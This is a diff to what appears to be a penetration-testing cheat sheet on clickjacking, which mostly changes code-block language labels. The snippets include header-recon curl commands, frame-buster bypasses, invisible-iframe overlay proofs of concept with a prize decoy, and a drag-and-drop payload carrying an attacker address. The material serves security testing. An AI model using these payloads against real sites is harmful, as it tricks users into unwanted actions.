@@ -40,19 +40,19 @@ Clickjacking embeds an application interface inside another page and disguises o
 <summary>Detection &amp; Recon</summary>
 
 {% code title="Absence of BOTH is the bug. A weak X-Frame-Options (ALLOW-FROM, or no XFO but CSP present) still needs per-browser testing." overflow="wrap" %}
-```text
+```bash
 curl -sI https://target.tld/ | grep -iE 'x-frame-options|content-security-policy'
 ```
 {% endcode %}
 
 {% code title="Chrome/Firefox log a console error like &#x27;Refused to display ... in a frame because it set X-Frame-Options to DENY&#x27; when protected." overflow="wrap" %}
-```text
+```html
 <!doctype html><iframe src="https://target.tld/sensitive-action" width=900 height=700></iframe>
 ```
 {% endcode %}
 
 {% code title="Common patterns: if (top != self) top.location = self.location; or if (top.location != location) ..." overflow="wrap" %}
-```text
+```bash
 curl -s https://target.tld/ | grep -iE 'top\.location|self !?== ?top|frameElement|window\.top'
 ```
 {% endcode %}
@@ -70,7 +70,7 @@ burp: Repeater -> strip request, resend -> check 'X-Frame-Options' & 'Content-Se
 {% endcode %}
 
 {% code title="The modern replacement is CSP frame-ancestors. Flag ALLOW-FROM as a finding even though it &#x27;looks&#x27; configured." overflow="wrap" %}
-```text
+```http
 X-Frame-Options: ALLOW-FROM https://trusted.tld
 ```
 {% endcode %}
@@ -82,13 +82,13 @@ X-Frame-Options: ALLOW-FROM https://trusted.tld
 <summary>X-Frame-Options &amp; CSP frame-ancestors</summary>
 
 {% code title="DENY &gt; SAMEORIGIN for pages that never need self-framing." overflow="wrap" %}
-```text
+```http
 X-Frame-Options: DENY
 ```
 {% endcode %}
 
 {% code title="Chrome historically only checked the top-level frame&#x27;s origin for SAMEORIGIN, enabling nested-frame bypasses in some versions." overflow="wrap" %}
-```text
+```http
 X-Frame-Options: SAMEORIGIN
 ```
 {% endcode %}
@@ -118,7 +118,7 @@ frame-ancestors present but XFO absent (or vice-versa) — test in MULTIPLE brow
 {% endcode %}
 
 {% code title="Unlike CSP, XFO has no valid &lt;meta http-equiv&gt; form. Only the real header counts." overflow="wrap" %}
-```text
+```html
 <meta http-equiv="X-Frame-Options" content="DENY">
 ```
 {% endcode %}
@@ -130,25 +130,25 @@ frame-ancestors present but XFO absent (or vice-versa) — test in MULTIPLE brow
 <summary>Frame-Buster Bypass</summary>
 
 {% code title="Keep allow-forms/allow-scripts so the victim UI is interactive; just deny top-navigation. The original HTML5 sandbox frame-busting bypass." overflow="wrap" %}
-```text
+```html
 <iframe sandbox="allow-forms allow-scripts allow-same-origin" src="https://target.tld"></iframe>
 ```
 {% endcode %}
 
 {% code title="Modern approach: prefer the sandbox method above — race conditions are flaky across browsers." overflow="wrap" %}
-```text
+```html
 <iframe src="..." onload="setInterval(function(){var i=document.getElementById('f'); i.src=i.src;},10)"> (counter-reload)
 ```
 {% endcode %}
 
 {% code title="Modern browsers restrict onbeforeunload text and require user interaction, reducing reliability — historical technique." overflow="wrap" %}
-```text
+```javascript
 window.onbeforeunload = function(){ return 'stay?'; }  // attacker page prompts before the buster navigates away
 ```
 {% endcode %}
 
 {% code title="Document it for legacy/enterprise IE engagements; irrelevant on modern browsers." overflow="wrap" %}
-```text
+```html
 <iframe security="restricted" src="https://target.tld"></iframe>  (legacy IE)
 ```
 {% endcode %}
@@ -172,7 +172,7 @@ Server-side defense the buster SHOULD pair with:\nif (top != self) { document.do
 <summary>PoC Construction &amp; Overlays</summary>
 
 {% code title="Switch opacity to ~0.3 during development to align the iframe over the decoy, then set 0 for the live PoC." overflow="wrap" %}
-```text
+```html
 <style>iframe{position:absolute;top:0;left:0;width:100%;height:100%;opacity:0.0;z-index:2}
 #decoy{position:absolute;top:300px;left:380px;z-index:1}</style>
 <button id=decoy>Click to win a prize!</button>
@@ -187,13 +187,13 @@ iframe { transform: scale(5); transform-origin: 0 0; }
 {% endcode %}
 
 {% code title="Adjust the negative offsets to slide the desired button into the cropped viewport." overflow="wrap" %}
-```text
+```html
 <div style="overflow:hidden;width:120px;height:40px;position:absolute;top:200px;left:200px"><iframe src="https://target.tld/confirm" style="position:absolute;top:-540px;left:-260px;width:1200px;height:900px;opacity:0"></iframe></div>
 ```
 {% endcode %}
 
 {% code title="Use a custom cursor image positioned via mousemove JS, offset from the actual pointer location." overflow="wrap" %}
-```text
+```html
 <iframe src="https://target.tld/page#scroll-to-anchor"> + pointer-events trickery / cursor spoofing image
 ```
 {% endcode %}
@@ -223,7 +223,7 @@ ondragstart sets dataTransfer with attacker text; victim is tricked into draggin
 {% endcode %}
 
 {% code title="Pair with a hidden iframe of the target&#x27;s editable field positioned at the drop target." overflow="wrap" %}
-```text
+```html
 <div draggable="true" ondragstart="event.dataTransfer.setData('text','attacker@evil.tld')">Drag me!</div>
 ```
 {% endcode %}
